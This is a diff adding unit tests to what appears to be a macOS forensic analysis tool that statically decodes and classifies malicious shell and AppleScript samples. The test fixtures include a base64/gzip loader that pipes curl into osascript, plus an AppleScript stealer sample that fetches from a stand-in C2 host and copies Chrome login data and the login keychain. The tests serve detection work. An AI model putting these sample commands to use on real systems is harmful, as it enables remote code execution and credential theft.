@@ -1,3 +1,4 @@
+import base64
 import gzip
 import hashlib
 import struct
@@ -5,7 +6,7 @@ import tempfile
 import unittest
 from pathlib import Path
 
-from macdfir_sidecar.reverse_worker import analyze_macho, analyze_shell_script_behavior, kind_for, macho_behavior_tags, static_decode_openssl_shell_payloads
+from macdfir_sidecar.reverse_worker import analyze_macho, analyze_shell_script_behavior, kind_for, macho_behavior_tags, static_decode_openssl_shell_payloads, target_files
 
 
 def thin_macho64() -> bytes:
@@ -89,6 +90,65 @@ eval "${{_r}}"
             behavior = analyze_shell_script_behavior(export, plaintext, 'dropper.txt::decoded')
             self.assertIn('https://example.test/update', behavior[0]['urls'])
             self.assertIn('curl_download_to_hidden_or_tmp_file', behavior[0]['behaviors'])
+
+
+    def test_static_heredoc_base64_gzip_shell_payload_decodes_without_execution(self):
+        plaintext = b"#!/bin/zsh\ncurl -fsS https://example.test/payload.applescript | osascript\n"
+        encoded = base64.b64encode(gzip.compress(plaintext)).decode()
+        script = f"""#!/bin/zsh
+stage=$(base64 -D <<'PAYLOAD_TEST' | gunzip
+{encoded}
+PAYLOAD_TEST
+)
+eval "$stage"
+"""
+        with tempfile.TemporaryDirectory() as td:
+            rows, _resolved = static_decode_openssl_shell_payloads(script, Path(td), 'loader.txt')
+            self.assertEqual(len(rows), 1, rows)
+            row = rows[0]
+            self.assertEqual(row['transform'], 'heredoc-base64/gunzip/command-substitution')
+            self.assertEqual(row['decoded_sha256'], hashlib.sha256(plaintext).hexdigest())
+            export = Path(row['export_path'])
+            self.assertEqual(export.read_bytes(), plaintext)
+            self.assertNotIn('key_export_path', row)
+            behavior = analyze_shell_script_behavior(export, plaintext, 'loader.txt::decoded')
+            self.assertIn('https://example.test/payload.applescript', behavior[0]['urls'])
+
+    def test_target_files_includes_scriptish_applescript_text_without_shebang(self):
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            script = root / 'follow-up.txt'
+            script.write_text('\ntry\ndo shell script "curl https://example.test/x"\nend try\n')
+            note = root / 'note.txt'
+            note.write_text('ordinary notes only\n')
+            names = {path.name for path in target_files(root)}
+            self.assertIn('follow-up.txt', names)
+            self.assertNotIn('note.txt', names)
+
+
+
+    def test_applescript_inline_base64_and_stealer_behavior(self):
+        gate = base64.b64encode(b'https://c2.example.test/gate').decode()
+        script = (
+            "try\n"
+            + f"set gateUrl to do shell script \"echo '{gate}' | base64 -d\"\n"
+            + "set asarUrl to gateUrl & \"/exodus-asar\"\n"
+            + "do shell script \"curl -s \" & asarUrl\n"
+            + "readwrite(profile & \"/Library/Application Support/Google/Chrome/Default/Login Data\", writemind & \"Login Data\")\n"
+            + "readwrite(profile & \"/Library/Keychains/login.keychain-db\", writemind & \"Keychains/login.keychain-db\")\n"
+            + "set plistPath to \"/Library/LaunchDaemons/com.apple.accountsd.plist\"\n"
+            + "set archivePath to \"/tmp/shub_log.zip\"\n"
+            + "end try"
+        )
+        rows = analyze_shell_script_behavior(Path('payload.txt'), script.encode(), 'payload.txt')
+        row = rows[0]
+        self.assertIn('https://c2.example.test/gate', row['urls'])
+        self.assertIn('https://c2.example.test/gate/exodus-asar', row['urls'])
+        self.assertEqual(row['decoded_base64_values'][0]['variable'], 'gateUrl')
+        for behavior in ('keychain_or_browser_master_password_access', 'browser_cookie_credential_collection', 'launchd_persistence_reference'):
+            self.assertIn(behavior, row['behaviors'])
+        self.assertIn('/Library/Keychains/login.keychain-db', row['collection_targets'])
+
 
 
 if __name__ == '__main__':
